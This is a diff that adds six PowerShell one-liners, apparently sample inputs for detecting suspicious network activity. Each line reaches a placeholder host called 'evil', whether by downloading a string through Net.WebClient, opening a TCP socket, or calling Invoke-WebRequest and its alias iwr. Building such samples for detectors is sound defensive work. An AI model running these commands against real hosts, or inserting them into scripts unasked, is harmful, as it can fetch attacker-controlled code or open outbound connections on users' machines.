@@ -1,0 +1,6 @@
+(New-Object Net.WebClient).DownloadString('http://evil')
+[System.Net.Sockets.TcpClient]::new('evil',80)
+iwr http://evil
+iwr -Uri http://evil
+iwr -useb evil
+Invoke-WebRequest evil
